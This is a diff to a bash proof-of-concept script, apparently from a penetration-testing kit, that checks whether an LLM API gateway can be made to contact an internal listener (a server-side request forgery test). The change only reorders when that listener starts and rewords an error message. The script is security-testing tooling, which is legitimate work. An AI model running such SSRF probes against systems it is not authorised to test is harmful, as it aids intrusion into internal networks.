@@ -18,8 +18,15 @@ PORT="${PORT:-9009}"
 HIT="/tmp/ptk-ssrf-hit.json"
 HERE="$(cd "$(dirname "$0")" && pwd)"
 
+# Start the listener (if not already running). If the port is already bound,
+# the existing listener will capture the traffic — that's fine.
+python3 "$HERE/internal_listener.py" "$INTERNAL_IP" "$PORT" "$HIT" 2>/dev/null &
+LISTENER_PID=$!
+trap 'kill "$LISTENER_PID" 2>/dev/null' EXIT
+sleep 1
+
 ###############################################################################
-# Pre-flight checks
+# Pre-flight checks (after listener start attempt)
 ###############################################################################
 for dep in curl python3; do
   if ! command -v "$dep" >/dev/null 2>&1; then
@@ -41,17 +48,10 @@ echo "[poc] gateway reachable at ${GATEWAY} (HTTP ${GW_CODE})"
 LISTEN_CODE=$(curl -s -m 5 -o /dev/null -w '%{http_code}' "http://${INTERNAL_IP}:${PORT}/" 2>/dev/null || echo "000")
 if [ "$LISTEN_CODE" = "000" ]; then
   echo "ERROR: listener not reachable at http://${INTERNAL_IP}:${PORT}/" >&2
-  echo "  start: python3 $HERE/internal_listener.py ${INTERNAL_IP} ${PORT} ${HIT}" >&2
+  echo "  start manually: python3 $HERE/internal_listener.py ${INTERNAL_IP} ${PORT} ${HIT}" >&2
   exit 1
 fi
 echo "[poc] listener reachable at http://${INTERNAL_IP}:${PORT}/ (HTTP ${LISTEN_CODE})"
-
-# Start listener if not already running (best effort; if already bound, the existing
-# listener will capture the traffic)
-python3 "$HERE/internal_listener.py" "$INTERNAL_IP" "$PORT" "$HIT" 2>/dev/null &
-LISTENER_PID=$!
-trap 'kill "$LISTENER_PID" 2>/dev/null' EXIT
-sleep 1
 
 payload='{"model":"gpt-4o","messages":[{"role":"user","content":"PTK-SSRF-01"}]}'
 
